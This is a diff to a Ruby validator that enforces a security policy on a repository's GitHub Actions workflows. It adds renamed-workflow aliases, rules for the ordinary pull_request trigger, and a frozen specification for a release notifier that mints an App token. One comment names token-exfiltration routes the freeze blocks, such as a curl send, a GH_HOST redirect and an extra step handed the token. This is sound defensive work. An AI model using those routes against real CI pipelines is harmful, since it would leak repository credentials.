@@ -63,6 +63,16 @@ end
 # with its guard step frozen; step two installed it and listed it here.
 PORTABLE_HOSTED_WORKFLOWS = %w[plugin-bump-check.yml surface-mirror-check.yml pr-readiness.yml prose-size-check.yml prose-ambiguity-check.yml].freeze
 
+# #659: exactly one installed path per guard while #661 moves the workflow files.
+# Resolve only these explicit replacements to the existing policy table keys.
+PORTABLE_HOSTED_ALIASES = {
+  "plugin-bump-check-pr.yml" => "plugin-bump-check.yml",
+  "surface-mirror-check-pr.yml" => "surface-mirror-check.yml",
+  "pr-readiness-pr.yml" => "pr-readiness.yml",
+  "prose-size-check-pr.yml" => "prose-size-check.yml",
+  "prose-ambiguity-check-pr.yml" => "prose-ambiguity-check.yml"
+}.freeze
+
 # REGISTERED AHEAD OF ITS FILE, A PERMANENT TIER (docs/GATE-CONFIGURATION.md,
 # the new-workflow rule; Chrollo, hanten on #135): a portable, hosted
 # pull-request workflow this policy knows and judges wherever it sits, staged
@@ -88,8 +98,7 @@ BUILDER_WORKFLOWS = %w[surface-mirror-regenerate.yml].freeze
 # main's trusted validator knows its exact shape when the second PR lands.
 PENDING_UNIT_TEST_WORKFLOWS = %w[].freeze
 REQUIRED_UNIT_TEST_WORKFLOWS = %w[unit-tests.yml].freeze
-# Freeze both job bounds for each trigger set. Admit the 20-minute forms
-# here before either workflow file moves from the current 10-minute bound.
+# Freeze the reviewed unit-test forms, including the action-pin migration.
 UNIT_TESTS_WORKFLOW_SHA256_BY_TRIGGERS = {
   %w[pull_request] => %w[
     a0dc82c96af76084f26e971584e905644d1808097fc430bedd33e46fee539d94
@@ -98,6 +107,8 @@ UNIT_TESTS_WORKFLOW_SHA256_BY_TRIGGERS = {
   %w[pull_request push] => %w[
     66245a56a3752362b63595c08d465a2496aa40f0a011a25d932c5ac1542375ec
     593839dfd54a953ec2a6fbc13fb1b35ad984a9dd02d7f90529aaa0a7f95c8c98
+    180abcb2d5257424df916411961f926c4b3df5864f7a613ec86f5c875e3b3f60
+    94127e4e27b53d2e30decde48991e447d218206939a063370f7a7c7089fd511d
   ].freeze
 }.freeze
 
@@ -107,9 +118,82 @@ UNIT_TESTS_WORKFLOW_SHA256_BY_TRIGGERS = {
 # the thing a PR-controlled diff could add to gain a privileged trigger this
 # policy never reasoned about, so silence is not an option the fail-closed
 # design allows.
+# A RELEASE NOTIFIER (zheref/hatsu#595): on `release: published` it mints a
+# GitHub App token for zheref/bankai-site alone and sends that repository one
+# `source-released` dispatch. It checks out nothing, runs no script from this
+# repository and holds no GITHUB_TOKEN permission (`permissions: {}`); its only
+# credential is the App's token, whose two secrets live in the GitHub
+# Environment RELEASE_ENVIRONMENT (the maintainer's ruling of 2026-12-02 on
+# HA-PR-#644). The maintainer restricts that environment to `v*` tags in the
+# repository's settings; no file here can set or check that rule. The two-PR
+# order is unit-tests.yml's: step one
+# registers it in PENDING_RELEASE_WORKFLOWS and stages it at templates/<name>,
+# where the self-test judges it as if installed; step two copies that file byte
+# for byte to .github/workflows/, moves its name to REQUIRED_RELEASE_WORKFLOWS,
+# which makes its absence a refusal, and removes templates/<name>, which
+# nothing reads once the file is installed. Frozen to
+# reviewed full-file digests: an edit is a new digest reviewed here first.
+PENDING_RELEASE_WORKFLOWS = %w[].freeze
+REQUIRED_RELEASE_WORKFLOWS = %w[notify-site.yml].freeze
+RELEASE_WORKFLOW_SHA256 = {
+  "notify-site.yml" => %w[
+    8e19e0274a51843e173582338b3614c0a7cd41424ac63072072d7f7ea321b687
+  ].freeze
+}.freeze
+RELEASE_WORKFLOWS = (PENDING_RELEASE_WORKFLOWS + REQUIRED_RELEASE_WORKFLOWS).freeze
+# What the notifier's acceptance criteria rest on, each held BY NAME in
+# validate_release_workflow so a reviewed digest bump can never widen it in
+# silence (QA-17; Nobunaga N1, Phinks P-A1, Feitan on HA-PR-#644): the job's
+# wake condition, the environment its secrets come from, the token the mint
+# step asks for, and where the one send goes.
+RELEASE_JOB_GUARD = "${{ github.repository == 'zheref/hatsu' && github.event.release.draft == false && github.event.release.prerelease == false }}"
+# The one GitHub Environment the job may name, as a plain scalar: unquoted,
+# untagged, unanchored, on one line. The Jiraiya App's id and key are that
+# environment's secrets, never repository secrets, and the maintainer restricts
+# it to `v*` tags (a repository setting, docs/GATE-CONFIGURATION.md). A job
+# without this line reads repository secrets only, and a job naming another
+# environment reads another set under another rule. Either is refused by name
+# (Feitan S1 on HA-PR-#644).
+RELEASE_ENVIRONMENT = "bankai-site-notify"
+RELEASE_MINT_ACTION = "actions/create-github-app-token@"
+RELEASE_MINT_WITH = {
+  "app-id" => "${{ secrets.JIRAIYA_APP_ID }}",
+  "private-key" => "${{ secrets.JIRAIYA_APP_PRIVATE_KEY }}",
+  "owner" => "zheref",
+  "repositories" => "bankai-site",
+  "permission-contents" => "write"
+}.freeze
+RELEASE_DISPATCH_TARGET = "repos/zheref/bankai-site/dispatches"
+RELEASE_CREDENTIAL_STEP = "Require the Jiraiya App credential"
+RELEASE_REFUSED_STEP_IF = "${{ failure() && steps.token.outcome == 'failure' }}"
+# The structure around them, frozen by name too (Nobunaga N8 on HA-PR-#644): with
+# a reviewed digest bump, a GH_HOST in an env:, an extra step handed the token, a
+# curl send, a defaults: block, a neutered credential script, another pin of the
+# mint action or another shell would otherwise pass every named check. So the
+# root and job keys, the four steps in order with their exact keys, each step's
+# env: map and shell:, the mint action's exact pin, and each run: script by its
+# own sha256 are held here; the whole-file digest stays the outer pin.
+RELEASE_ROOT_KEYS = %w[name on permissions concurrency jobs].freeze
+RELEASE_JOB_KEYS = %w[if runs-on environment timeout-minutes steps].freeze
+RELEASE_MINT_ACTION_PIN = "actions/create-github-app-token@f418cff399f7aef4c2f0ad47e25ca7a6abbdd6fc"
+RELEASE_STEPS = [
+  { "name" => RELEASE_CREDENTIAL_STEP, "keys" => %w[name env shell run],
+    "env" => { "HAS_APP_ID" => "${{ secrets.JIRAIYA_APP_ID != '' }}",
+               "HAS_APP_PRIVATE_KEY" => "${{ secrets.JIRAIYA_APP_PRIVATE_KEY != '' }}" },
+    "run_sha256" => "0a32db3d544b2a284975ae59be5e32b75b2846fe4f729d9f88daf5d7a4edc826" },
+  { "name" => "Mint a token for zheref/bankai-site only", "keys" => %w[name id uses with] },
+  { "name" => "Send source-released to zheref/bankai-site", "keys" => %w[name env shell run],
+    "env" => { "GH_TOKEN" => "${{ steps.token.outputs.token }}",
+               "SOURCE_REPOSITORY" => "${{ github.repository }}",
+               "RELEASE_TAG" => "${{ github.event.release.tag_name }}" },
+    "run_sha256" => "7e1eec33a5550bb5db88db1cecaa3449c94ad6a4cd456dc216d89dd5cc8238e3" },
+  { "name" => "Say the site was not notified when the token was refused", "keys" => %w[name if shell run],
+    "run_sha256" => "87b5f3f8371226f0baa81606ae13ce84e3dca68f20871562801c46b57c3a5bad" }
+].freeze
+
 PRIVILEGED_WORKFLOWS = (PORTABLE_HOSTED_WORKFLOWS + PENDING_HOSTED_WORKFLOWS + BUILDER_WORKFLOWS).freeze
-KNOWN_WORKFLOWS = (PRIVILEGED_WORKFLOWS +
-  PENDING_UNIT_TEST_WORKFLOWS + REQUIRED_UNIT_TEST_WORKFLOWS).freeze
+KNOWN_WORKFLOWS = (PRIVILEGED_WORKFLOWS + PORTABLE_HOSTED_ALIASES.keys +
+  PENDING_UNIT_TEST_WORKFLOWS + REQUIRED_UNIT_TEST_WORKFLOWS + RELEASE_WORKFLOWS).freeze
 
 EXPECTED_JOBS = {
   "plugin-bump-check.yml" => "check",
@@ -176,7 +260,9 @@ READINESS_CONCURRENCY_GROUP = 'pr-readiness-${{ github.event.pull_request.number
 # an input (the stamp source, and the manifest --manifest renders into every
 # mirror); `surfaces/**` is NOT (it is the GENERATED OUTPUT this workflow
 # itself writes, never an input to wake on — see the workflow's own comment).
-REGENERATE_PATHS = %w[
+REGENERATE_GUARD_PATH = ".github/workflows/surface-mirror-check.yml".freeze
+REGENERATE_RENAMED_GUARD_PATH = ".github/workflows/#{PORTABLE_HOSTED_ALIASES.key(File.basename(REGENERATE_GUARD_PATH))}".freeze
+REGENERATE_PATHS = %W[
   claude/**
   .claude-plugin/**
   contracts/**
@@ -184,7 +270,7 @@ REGENERATE_PATHS = %w[
   nen/**
   scripts/surface_*
   templates/**
-  .github/workflows/surface-mirror-check.yml
+  #{REGENERATE_GUARD_PATH}
 ].freeze
 
 # Per-(workflow, event) expected `paths:` filter. A workflow/event pair absent
@@ -276,15 +362,18 @@ ALLOWED_TYPE_SHAPES = HARDENED_TYPES.keys.each_with_object({}) do |file, memo|
   memo[file] = [BASE_TYPES.fetch(file), HARDENED_TYPES.fetch(file)]
 end.freeze
 
-# The only events a privileged job in this repository may be triggered by. All
-# run in the BASE repository context with a credential, so this list is the
-# trust boundary and widening it again is a maintainer ruling, not an edit.
+# The only events a privileged job in this repository may be triggered by.
+# During the migration each job may use either PR event with its exact types.
 # `pull_request_review_thread` was admitted here briefly and REMOVED: it is a
 # webhook event, not an Actions trigger, so a workflow naming it cannot register.
 # Confirmed against GitHub's event reference after the automated reviewer flagged
 # it on #78. CON-32(d) -- thread resolution -- therefore has NO trigger available
 # and its staleness is a named limitation rather than an oversight.
-ALLOWED_TRIGGERS = %w[pull_request_target pull_request_review].freeze
+ALLOWED_TRIGGERS = %w[pull_request_target pull_request pull_request_review].freeze
+PULL_REQUEST_READ_PERMISSIONS = {
+  "plugin-bump-check.yml" => %w[pull-requests],
+  "pr-readiness.yml" => %w[actions pull-requests]
+}.freeze
 # WHEN the exact-head check run is created. `:start` opens it `in_progress` and
 # PATCHes a conclusion at the end -- right for a guard whose job IS the verdict.
 # `:end` creates it once, already completed, AFTER the work.
@@ -447,12 +536,8 @@ PROSE_FROZEN_GUARD = {
 CANON_LINT_WORKFLOW = "prose-ambiguity-check.yml"
 CANON_LINT_STEP = "Canon prose lint"
 CANON_LINT_NODE_STEP = "Set up Node for the canon prose lint"
-# Pinned by full commit SHA (SEC-14), as READINESS_RENDERED_CHECKOUT is: the job holds a
-# checks: write token, so this setup action is admitted at this SHA only. The job's two
-# first-party actions/checkout@v7 steps stay on ADMITTED_USES' vetted tag, as every PR
-# workflow's do; pinning those by SHA is a landing of its own across the five
-# pull_request_target workflows (seven files carry actions/checkout@v7: unit-tests.yml
-# and surface-mirror-regenerate.yml too). v7.1.0.
+# Pinned by full commit SHA (SEC-14). The job holds checks: write, so this
+# setup action is admitted at this SHA only, for v7.1.0.
 CANON_LINT_NODE_USES = "actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1"
 CANON_LINT_FROZEN_NODE = {
   "uses" => CANON_LINT_NODE_USES,
@@ -816,6 +901,10 @@ TENKAI_PLAIN_REF = %r{\A(?!.*\.\.)(?!.*//)[A-Za-z0-9][A-Za-z0-9._/-]{0,99}\z}.fr
 TENKAI_RENDERED_PAIRS = [%w[true false], %w[false true]].freeze
 READINESS_RENDERED_HEAD_CHECKOUT = READINESS_FROZEN_HEAD_CHECKOUT.merge("uses" => READINESS_RENDERED_CHECKOUT).freeze
 READINESS_RENDERED_TRUSTED_CHECKOUT = READINESS_FROZEN_TRUSTED_CHECKOUT.merge("uses" => READINESS_RENDERED_CHECKOUT).freeze
+PULL_REQUEST_CHECKOUT_STEPS = {
+  "Checkout PR head (data only — nothing from here is executed)" => READINESS_RENDERED_HEAD_CHECKOUT,
+  "Checkout guard code from the trusted workflow revision" => READINESS_RENDERED_TRUSTED_CHECKOUT
+}.freeze
 READINESS_RENDERED_POLICY = {
   "env" => {
     "TENKAI_GUARD_REQUIRED" => TENKAI_BOOLEAN
@@ -1447,6 +1536,7 @@ PR_WORKFLOWS = (PORTABLE_HOSTED_WORKFLOWS + PENDING_HOSTED_WORKFLOWS).freeze
   "CHECK_CREATION" => [CHECK_CREATION.keys, PR_WORKFLOWS],
   "BUILDER_TRIGGERS" => [BUILDER_TRIGGERS.keys, BUILDER_WORKFLOWS],
   "BUILDER_PERMISSIONS" => [BUILDER_PERMISSIONS.keys, BUILDER_WORKFLOWS],
+  "RELEASE_WORKFLOW_SHA256" => [RELEASE_WORKFLOW_SHA256.keys, RELEASE_WORKFLOWS],
   "concurrency policies" => [CANCEL_IN_PROGRESS_REQUIRED + CANCEL_IN_PROGRESS_FORBIDDEN + ["pr-readiness.yml"], PRIVILEGED_WORKFLOWS]
 }.each do |table, (have, want)|
   next if have.sort == want.sort
@@ -1541,10 +1631,9 @@ PR_ROOT_SCRIPT_AT_COMMAND = /(?:^|[;&|({]\s*|\b(?:then|do|else)\s+)(?:(?:sh|bash
 TRUSTED_ONLY_DATA = %w[nen/contract.json nen/gates.json nen/workflow.json].freeze
 
 # Refs that denote a revision the pull request cannot control. `github.sha` is
-# trusted on `pull_request_target` (last commit on the default branch) but NOT on
-# `pull_request_review`, where it is the last MERGE COMMIT ON THE PR BRANCH -- so
-# a workflow subscribing to review events must use the base SHA, which is trusted
-# on every admitted event. Found by the automated reviewer on #78.
+# trusted on `pull_request_target` (last commit on the default branch). On
+# `pull_request` and `pull_request_review` it can point to PR-controlled code.
+# The exact event base is trusted on every admitted event.
 BASE_SHA_REF = "${{ github.event.pull_request.base.sha }}".freeze
 GITHUB_SHA_REF = "${{ github.sha }}".freeze
 
@@ -1783,14 +1872,14 @@ ADMITTED_USES = [
   "actions/checkout@v7",
   "peter-evans/create-pull-request@22a9089034f40e5a961c8808d113e2c98fb63676"
 ].freeze
+PULL_REQUEST_USES = [READINESS_RENDERED_CHECKOUT].freeze
 ADMITTED_STEP_ENV = %w[
   GH_TOKEN REPO HEAD_SHA PR BASE_SHA PR_BODY CHECK_ID JOB_STATUS PINNED_REF NEN_BIN
   NEN STAMP RUN_ID EVENT_HEAD TITLE SUMMARY
 ].freeze
-# `extra_uses` / `extra_env`: admitted for ONE workflow's job only -- the
-# rendered pr-readiness.yml's SHA-pinned checkout and TENKAI_* keys -- so no
-# other workflow's allowlist grows.
-def refuse_unadmitted_step_shapes(path, job_name, job, step_maps, job_keys, extra_uses: [], extra_env: [])
+# `extra_uses` / `extra_env` carry the exceptions selected by the caller for
+# the exact workflow form it validates.
+def refuse_unadmitted_step_shapes(path, job_name, job, step_maps, job_keys, admitted_uses: ADMITTED_USES, extra_uses: [], extra_env: [])
   extra = job.keys - job_keys
   fail_policy("#{path} job #{job_name} carries #{extra.join(", ")}, which this policy does not admit (#{job_keys.join(", ")} only)") unless extra.empty?
   step_maps.each do |step|
@@ -1799,7 +1888,7 @@ def refuse_unadmitted_step_shapes(path, job_name, job, step_maps, job_keys, extr
     fail_policy("#{path} step #{name} carries #{extra.join(", ")}, which this policy does not admit") unless extra.empty?
     if step.key?("uses")
       uses = scalar(step["uses"])
-      fail_policy("#{path} step #{name} uses #{uses.inspect}, which is not an admitted action (#{ADMITTED_USES.join(", ")})") unless (ADMITTED_USES + extra_uses).include?(uses)
+      fail_policy("#{path} step #{name} uses #{uses.inspect}, which is not an admitted action (#{admitted_uses.join(", ")})") unless (admitted_uses + extra_uses).include?(uses)
       fail_policy("#{path} step #{name} both runs and uses an action") if step.key?("run")
     end
     if step.key?("run")
@@ -1840,8 +1929,7 @@ end
 # is per-workflow (see CANCEL_IN_PROGRESS_REQUIRED / _FORBIDDEN); `pr-readiness.yml`
 # has its own per-PR non-cancelling concurrency policy in
 # validate_readiness_concurrency.
-def validate_concurrency(path, root)
-  basename = File.basename(path)
+def validate_concurrency(path, root, basename: File.basename(path))
   concurrency = mapping(root.fetch("concurrency") { fail_policy("#{path} has no concurrency block") }, "#{path} concurrency")
   fail_policy("#{path} concurrency must declare a group") unless concurrency.key?("group")
   extra = concurrency.keys - %w[group cancel-in-progress]
@@ -2133,7 +2221,15 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
   reject_duplicate_keys(document.root, path)
   root = mapping(document.root, path)
   triggers = mapping(root.fetch("on") { fail_policy("#{path} has no on mapping") }, "#{path} on")
-  expected_shapes = ALLOWED_TYPE_SHAPES.fetch(File.basename(path)) { fail_policy("#{path} has no declared trigger policy") }
+  basename = File.basename(path)
+  basename = PORTABLE_HOSTED_ALIASES.fetch(basename, basename)
+  expected_shapes = ALLOWED_TYPE_SHAPES.fetch(basename) { fail_policy("#{path} has no declared trigger policy") }
+  ordinary_pr = triggers.key?("pull_request")
+  if ordinary_pr
+    expected_shapes = expected_shapes.map do |shape|
+      shape.transform_keys { |event| event == "pull_request_target" ? "pull_request" : event }
+    end
+  end
   expected_events = expected_shapes.first.keys
   triggers.keys.each do |event|
     fail_policy("#{path} uses trigger #{event.inspect}, which is not an admitted privileged trigger") unless ALLOWED_TRIGGERS.include?(event)
@@ -2149,7 +2245,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     # pr-readiness.yml must judge every pull request, so they carry no filter;
     # surface-mirror-check.yml's own job only reads the surface-relevant tree,
     # so it may.
-    expected_paths = EXPECTED_PATHS.dig(File.basename(path), event)
+    expected_paths = EXPECTED_PATHS.dig(basename, event)
     allowed_keys = expected_paths ? %w[paths types] : %w[types]
     fail_policy("#{path} #{event} has unexpected keys") unless trigger.keys.sort == allowed_keys
     next unless expected_paths
@@ -2161,14 +2257,20 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
   if targets_pr && scalar(mapping(root["permissions"], "#{path} permissions")["checks"]) != "write"
     fail_policy("#{path} needs only checks: write to publish the exact-head result")
   end
-  validate_concurrency(path, root) unless File.basename(path) == "pr-readiness.yml"
+  if ordinary_pr
+    expected_permissions = { "checks" => "write", "contents" => "read" }
+    PULL_REQUEST_READ_PERMISSIONS.fetch(basename, []).each { |name| expected_permissions[name] = "read" }
+    permissions = mapping(root["permissions"], "#{path} permissions").transform_values { |node| scalar(node) }
+    fail_policy("#{path} pull_request permissions must match the declared permissions") unless permissions == expected_permissions
+  end
+  validate_concurrency(path, root, basename: basename) unless basename == "pr-readiness.yml"
 
   jobs = mapping(root.fetch("jobs") { fail_policy("#{path} has no jobs mapping") }, "#{path} jobs")
-  expected_job = EXPECTED_JOBS.fetch(File.basename(path)) { fail_policy("#{path} has no declared job policy") }
+  expected_job = EXPECTED_JOBS.fetch(basename) { fail_policy("#{path} has no declared job policy") }
   fail_policy("#{path} job id must be exactly #{expected_job}") unless jobs.keys == [expected_job]
   jobs.each do |job_name, job_node|
     job = mapping(job_node, "#{path} job #{job_name}")
-    allowed_guards = ALLOWED_JOB_GUARDS.fetch(File.basename(path)) { fail_policy("#{path} has no declared job guard") }
+    allowed_guards = ALLOWED_JOB_GUARDS.fetch(basename) { fail_policy("#{path} has no declared job guard") }
     if targets_pr && !allowed_guards.include?(scalar(job["if"]))
       shapes = allowed_guards.length > 1 ? "bare or with the draft-skip conjunction" : "with the draft-skip conjunction"
       fail_policy("#{path} job #{job_name} needs the same-repository job guard, #{shapes}")
@@ -2180,7 +2282,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     runner = runner_node.is_a?(Psych::Nodes::Sequence) ? sequence(runner_node, "runs-on") : scalar(runner_node)
     allowed = approved_runner?(runner)
     fail_policy("#{path} job #{job_name} uses an unapproved runner #{runner.inspect}") unless allowed
-    if (PORTABLE_HOSTED_WORKFLOWS + PENDING_HOSTED_WORKFLOWS).include?(File.basename(path)) && runner != HOSTED_RUNNER
+    if (PORTABLE_HOSTED_WORKFLOWS + PENDING_HOSTED_WORKFLOWS).include?(basename) && runner != HOSTED_RUNNER
       fail_policy("#{path} is portable and must use GitHub-hosted ubuntu-latest")
     end
 
@@ -2192,7 +2294,14 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     steps = steps_node.children
     step_maps = steps.each_with_index.map { |node, index| mapping(node, "#{path} job #{job_name} step #{index + 1}") }
     step_names = step_maps.map { |step| scalar(step["name"]) }
-    fail_policy("#{path} job #{job_name} step set or order changed") unless ALLOWED_STEP_SHAPES.fetch(File.basename(path)).include?(step_names)
+    fail_policy("#{path} job #{job_name} step set or order changed") unless ALLOWED_STEP_SHAPES.fetch(basename).include?(step_names)
+    pr_checkouts = ordinary_pr ? PULL_REQUEST_CHECKOUT_STEPS : {}
+    pr_checkouts.each do |name, frozen|
+      if name == PULL_REQUEST_CHECKOUT_STEPS.keys.first && step_names.include?(TRAILER_GUARD_STEP)
+        frozen = frozen.merge("with" => frozen.fetch("with").merge("fetch-depth" => "0"))
+      end
+      require_frozen_step(step_maps.find { |step| scalar(step["name"]) == name }, frozen, "#{path} #{name.inspect}")
+    end
     # The readiness shape carries no freshness step: its guarantee is in the
     # verdict step, and EVERY step of the job is admitted only in its exact
     # frozen form (READINESS_FROZEN_STEPS), so no earlier step can reach the
@@ -2202,15 +2311,19 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     rendered = false
     integrity_rendered = false
     # The nen digest step (zheref/hatsu#230) and the bootstrap beside it.
-    digest_name, digest_frozen = NEN_DIGEST_STEPS[File.basename(path)]
+    digest_name, digest_frozen = NEN_DIGEST_STEPS[basename]
     carries_digest = digest_name && step_names.include?(digest_name)
     bootstrap_step = step_maps.find { |step| scalar(step["name"]).to_s.start_with?("Bootstrap nen at ") }
-    if File.basename(path) == "pr-readiness.yml"
-      # ONE form for the whole job, selected by the head checkout's `uses:`:
-      # Hatsu's own, or tenkai's rendering (READINESS_RENDERED_STEPS). Every
-      # step is then compared against that form alone, so the two never mix.
+    if basename == "pr-readiness.yml"
+      # The legacy event distinguishes forms by checkout pin. The ordinary PR
+      # forms share the pin, so use Tenkai's policy-step environment there.
       head_step = step_maps.find { |step| scalar(step["name"]) == READINESS_FROZEN_STEPS.keys.first }
-      rendered = head_step && head_step.key?("uses") && scalar(head_step["uses"]) == READINESS_RENDERED_CHECKOUT
+      rendered = if ordinary_pr
+                   policy = step_maps.find { |step| scalar(step["name"]) == "Enforce workflow runner policy from trusted workflow revision" }
+                   policy["env"] && mapping(policy["env"], "#{path} policy env").key?("TENKAI_GUARD_REQUIRED")
+                 else
+                   head_step && scalar(head_step["uses"]) == READINESS_RENDERED_CHECKOUT
+                 end
       validate_readiness_concurrency(path, root, require_non_cancelling: require_non_cancelling_readiness)
       # Tenkai's rendering carries no digest step, and Hatsu's own repository
       # carries only its own form, so no pull request there can trade the
@@ -2227,7 +2340,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     if carries_digest && bootstrap_step && scalar(bootstrap_step["run"]).to_s.include?("--version")
       fail_policy("#{path} step #{scalar(bootstrap_step["name"]).inspect} runs the bootstrapped nen (--version) before #{digest_name.inspect} has checked it")
     end
-    if File.basename(path) == "pr-readiness.yml"
+    if basename == "pr-readiness.yml"
       if rendered
         pin_step = step_maps.find { |step| scalar(step["name"]) == "Read the pinned nen ref from trusted nen/contract.json" }
         pin_env = pin_step && pin_step["env"] ? mapping(pin_step["env"], "#{path} rendered pin env") : {}
@@ -2237,6 +2350,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
       form = form.merge(scalar(bootstrap_step["name"]) => NEN_BOOTSTRAP_NEXT) if carries_digest && bootstrap_step
       kind = rendered ? "rendered" : "frozen"
       form.each do |name, frozen|
+        next if pr_checkouts.key?(name)
         frozen = digest_frozen if name == digest_name # the digest step's form (NEN_DIGEST_STEPS)
         require_frozen_step(step_maps.find { |step| scalar(step["name"]) == name }, frozen, "#{path} #{kind} readiness step #{name.inspect}")
       end
@@ -2250,17 +2364,18 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
         extra_env = integrity_rendered ? READINESS_INTEGRITY_ENV : READINESS_RENDERED_ENV
       end
     end
-    if File.basename(path) == "surface-mirror-check.yml"
+    if basename == "surface-mirror-check.yml"
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == DRIFT_STEP }, [DRIFT_FROZEN_GUARD, DRIFT_FROZEN_GUARD_NEXT], "#{path} #{DRIFT_STEP.inspect}")
     end
-    if File.basename(path) == PROSE_WORKFLOW
+    if basename == PROSE_WORKFLOW
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == PROSE_GUARD_STEP }, PROSE_FROZEN_GUARD,
                           "#{path} #{PROSE_GUARD_STEP.inspect}")
     end
-    if File.basename(path) == CANON_LINT_WORKFLOW
+    if basename == CANON_LINT_WORKFLOW
       if step_names == CANON_LINT_NEN_STEPS
         extra_env = ["SCRIPT_SHA256"]
         CANON_LINT_NEN_FROZEN_STEPS.each do |name, frozen|
+          next if pr_checkouts.key?(name)
           require_frozen_step(step_maps.find { |step| scalar(step["name"]) == name }, frozen,
                               "#{path} #{name.inspect}")
         end
@@ -2272,7 +2387,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
         extra_uses = [CANON_LINT_NODE_USES]
       end
     end
-    if File.basename(path) == "plugin-bump-check.yml"
+    if basename == "plugin-bump-check.yml"
       node_step = step_maps.find { |step| scalar(step["name"]) == PLUGIN_BUMP_NODE_STEP }
       step_maps.each do |step|
         if scalar(step["uses"]) == CANON_LINT_NODE_USES && scalar(step["name"]) != PLUGIN_BUMP_NODE_STEP
@@ -2286,7 +2401,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
         extra_uses = [CANON_LINT_NODE_USES]
       end
     end
-    if File.basename(path) == "plugin-bump-check.yml" && step_names.include?(TRAILER_GUARD_STEP)
+    if basename == "plugin-bump-check.yml" && step_names.include?(TRAILER_GUARD_STEP)
       trailer_step = step_maps.find { |step| scalar(step["name"]) == TRAILER_GUARD_STEP }
       require_frozen_step(trailer_step, TRAILER_FROZEN_GUARD, "#{path} #{TRAILER_GUARD_STEP.inspect}")
       head_step = step_maps.find { |step| scalar(step["name"]) == "Checkout PR head (data only — nothing from here is executed)" }
@@ -2295,15 +2410,15 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     end
     # The canon-contracts step in its one admitted form wherever
     # surface-mirror-check.yml carries it (zheref/hatsu#223, both steps landed).
-    if File.basename(path) == "surface-mirror-check.yml" && step_names.include?(CANON_CONTRACTS_STEP)
+    if basename == "surface-mirror-check.yml" && step_names.include?(CANON_CONTRACTS_STEP)
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == CANON_CONTRACTS_STEP }, CANON_CONTRACTS_FROZEN,
                           "#{path} #{CANON_CONTRACTS_STEP.inspect}")
     end
-    if File.basename(path) == "surface-mirror-check.yml" && step_names.include?(DIRECT_MATRIX_STEP)
+    if basename == "surface-mirror-check.yml" && step_names.include?(DIRECT_MATRIX_STEP)
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == DIRECT_MATRIX_STEP }, DIRECT_MATRIX_FROZEN,
                           "#{path} #{DIRECT_MATRIX_STEP.inspect}")
     end
-    if File.basename(path) == "surface-mirror-check.yml" && step_names.include?(REDACTION_FIXTURE_STEP)
+    if basename == "surface-mirror-check.yml" && step_names.include?(REDACTION_FIXTURE_STEP)
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == REDACTION_FIXTURE_STEP }, REDACTION_FIXTURE_FROZEN,
                           "#{path} #{REDACTION_FIXTURE_STEP.inspect}")
     end
@@ -2313,7 +2428,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == digest_name }, digest_frozen, "#{path} #{digest_name.inspect}")
     end
     if digest_name && bootstrap_step
-      bootstrap_form = if File.basename(path) == CANON_LINT_WORKFLOW
+      bootstrap_form = if basename == CANON_LINT_WORKFLOW
                          CANON_LINT_NEN_BOOTSTRAP
                        elsif carries_digest
                          NEN_BOOTSTRAP_NEXT
@@ -2322,12 +2437,14 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
                        end
       require_frozen_step(bootstrap_step, bootstrap_form, "#{path} #{scalar(bootstrap_step["name"]).inspect}")
     end
-    refuse_unadmitted_step_shapes(path, job_name, job, step_maps, PR_JOB_KEYS, extra_uses: extra_uses, extra_env: extra_env)
+    admitted_uses = ordinary_pr ? PULL_REQUEST_USES : ADMITTED_USES
+    refuse_unadmitted_step_shapes(path, job_name, job, step_maps, PR_JOB_KEYS, admitted_uses: admitted_uses,
+                                  extra_uses: extra_uses, extra_env: extra_env)
     starter = step_maps.first
     finisher = step_maps.last
-    expected_check_name = File.basename(path) == "plugin-bump-check.yml" ? "check" : job_name
+    expected_check_name = basename == "plugin-bump-check.yml" ? "check" : job_name
     exact_name = /(?:^|\s)-f name=#{Regexp.escape(expected_check_name)}(?:\s|$)/
-    creation = CHECK_CREATION.fetch(File.basename(path)) { fail_policy("#{path} has no declared check-creation policy") }
+    creation = CHECK_CREATION.fetch(basename) { fail_policy("#{path} has no declared check-creation policy") }
     if creation == :start
       start_env = mapping(starter["env"], "#{path} exact-head check env")
       unless scalar(starter["id"]) == "head_check" && scalar(start_env["HEAD_SHA"]) == "${{ github.event.pull_request.head.sha }}" && scalar(starter["run"])&.match?(exact_name)
@@ -2409,7 +2526,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
             # and neither of which is the trusted checkout.
             next if token =~ TRUSTED_PREFIX
             fail_policy("#{path} step #{scalar(step["name"]).inspect} reads #{token}#{data} " \
-                        "outside the trusted checkout; a pull_request_target job's cwd is the PR head")
+                        "outside the trusted checkout; this job's cwd is the PR head")
           end
         end
       end
@@ -2451,7 +2568,7 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
         refuse_run_expressions(path, step_map)
       end
     end
-    REQUIRED_STEP_ARGS.fetch(File.basename(path), {}).each do |step_name, spec|
+    REQUIRED_STEP_ARGS.fetch(basename, {}).each do |step_name, spec|
       step = step_maps.find { |candidate| scalar(candidate["name"]) == step_name }
       fail_policy("#{path} has no step named #{step_name.inspect}") unless step
       # #131's exact next form runs the TypeScript reader from .trusted. That
